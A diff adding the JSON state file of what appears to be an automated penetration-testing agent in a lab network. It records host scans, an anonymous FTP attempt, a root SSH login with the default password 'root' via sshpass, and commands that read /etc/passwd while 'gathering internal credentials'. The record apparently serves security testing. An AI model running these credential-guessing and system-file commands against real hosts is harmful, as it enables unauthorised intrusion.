@@ -1,0 +1,132 @@
+{
+  "step": 3,
+  "target_domain": "webserver.corp.local",
+  "resolved_ips": {
+    "@172.20.1.254": "172.20.2.10"
+  },
+  "subnet_discovered": "172.20.2.0/24",
+  "hosts_found": {
+    "172.20.2.1": {
+      "evaluation": {
+        "status": "legitimate",
+        "reason": "infrastructure device, not a target",
+        "exploitation_result": "none_attempted",
+        "last_updated_step": 12
+      },
+      "111": {
+        "service": "rpcbind",
+        "version": "2-4 (RPC #100000)"
+      }
+    },
+    "172.20.2.10": {
+      "evaluation": {
+        "status": "legitimate",
+        "reason": "web service responded to HTTP and HTTPS with valid credentials",
+        "exploitation_result": "success",
+        "last_updated_step": 12
+      },
+      "80": {
+        "service": "http",
+        "version": "nginx"
+      },
+      "443": {
+        "service": "ssl/http",
+        "version": "nginx"
+      }
+    },
+    "172.20.2.20": {
+      "evaluation": {
+        "status": "unknown",
+        "reason": "root access obtained, gathering internal credentials",
+        "exploitation_result": "success",
+        "last_updated_step": 12
+      },
+      "2121": {
+        "service": "ftp",
+        "version": "vsftpd (before 2.0.8) or WU-FTPD"
+      },
+      "2222": {
+        "service": "ssh",
+        "version": "OpenSSH 8.9p1 Ubuntu 3ubuntu0.6 (Ubuntu Linux; protocol 2.0)"
+      },
+      "3306": {
+        "service": "mysql",
+        "version": "MySQL 5.7.42-0ubuntu0.18.04.1"
+      },
+      "5900": {
+        "service": "vnc",
+        "version": "VNC (protocol 3.8)"
+      },
+      "8080": {
+        "service": "http",
+        "version": "Apache httpd 2.4.52 ((Ubuntu))"
+      }
+    },
+    "172.20.2.254": {
+      "evaluation": {
+        "status": "legitimate",
+        "reason": "infrastructure device, not a target",
+        "exploitation_result": "none_attempted",
+        "last_updated_step": 12
+      }
+    }
+  },
+  "honeypot_indicators": [],
+  "honeypot_suspected": false,
+  "honeypot_confirmed_ip": null,
+  "current_status": "last command: sshpass -p 'root' ssh -o StrictHostKeyChecking=no  at step 12",
+  "steps_completed": 12,
+  "command_history": [
+    {
+      "step": 8,
+      "command": "nmap -sV -p 2121,2222,3306,5900,8080 172.20.2.20 -oN -",
+      "output_snippet": "# Nmap 7.99 scan initiated Thu Apr 30 23:01:20 2026 as: /usr/lib/nmap/nmap -sV -p 2121,2222,3306,5900,8080 -oN - 172.20.2.20\nNmap scan report for web-prod-01.net_b (172.20.2.20)\nHost is up (0.00015s latency).\n\nPORT     STATE SERVICE VERSION\n2121/tcp "
+    },
+    {
+      "step": 9,
+      "command": "curl -s -u anonymous:anonymous ftp://172.20.2.20:2121/ -l",
+      "output_snippet": "[COMMAND FAILED] Exit code 67. No output produced."
+    },
+    {
+      "step": 10,
+      "command": "sshpass -p 'root' ssh -o StrictHostKeyChecking=no -o ConnectTimeout=5 -p 2222 root@172.20.2.20 'echo SUCCESS' 2>/dev/null && echo \"SUCCESS: root:root\"",
+      "output_snippet": "SUCCESS\nSUCCESS: root:root"
+    },
+    {
+      "step": 11,
+      "command": "sshpass -p 'root' ssh -o StrictHostKeyChecking=no -o ConnectTimeout=5 -p 2222 root@172.20.2.20 'id && uname -a' 2>/dev/null",
+      "output_snippet": "uid=0(root) gid=0(root) groups=0(root)\nLinux web-prod-01 5.15.0-91-generic #101-Ubuntu SMP Tue Nov 14 13:30:08 UTC 2023 x86_64 GNU/Linux"
+    },
+    {
+      "step": 12,
+      "command": "sshpass -p 'root' ssh -o StrictHostKeyChecking=no -o ConnectTimeout=5 -p 2222 root@172.20.2.20 \"cat /etc/passwd | grep -i ftp\" 2>/dev/null",
+      "output_snippet": "[OK] Command executed successfully, no output."
+    }
+  ],
+  "commands_per_ip": {
+    "172.20.1.254": [
+      "dig @172.20.1.254 webserver.corp.local +short"
+    ],
+    "172.20.2.0": [
+      "nmap -sn -T4 172.20.2.0/24 -oG - | grep \"Up\"..."
+    ],
+    "172.20.2.20": [
+      "nmap -sV 172.20.2.1 172.20.2.10 172.20.2.20 1...",
+      "nmap -sV -p 2121,2222,3306,5900,8080 172.20.2...",
+      "curl -s -u anonymous:anonymous ftp://172.20.2...",
+      "sshpass -p 'root' ssh -o StrictHostKeyCheckin..."
+    ],
+    "172.20.2.254": [
+      "nmap -sV 172.20.2.1 172.20.2.10 172.20.2.20 1...",
+      "nmap -sV 172.20.2.254 -oN -"
+    ],
+    "172.20.2.1": [
+      "nmap -sV 172.20.2.1 172.20.2.10 172.20.2.20 1..."
+    ],
+    "172.20.2.10": [
+      "nmap -sV 172.20.2.1 172.20.2.10 172.20.2.20 1...",
+      "curl -s -D - http://172.20.2.10/ -o /dev/null",
+      "curl -s -k -u root:root -o /dev/null -w \"%{ht..."
+    ]
+  }
+}
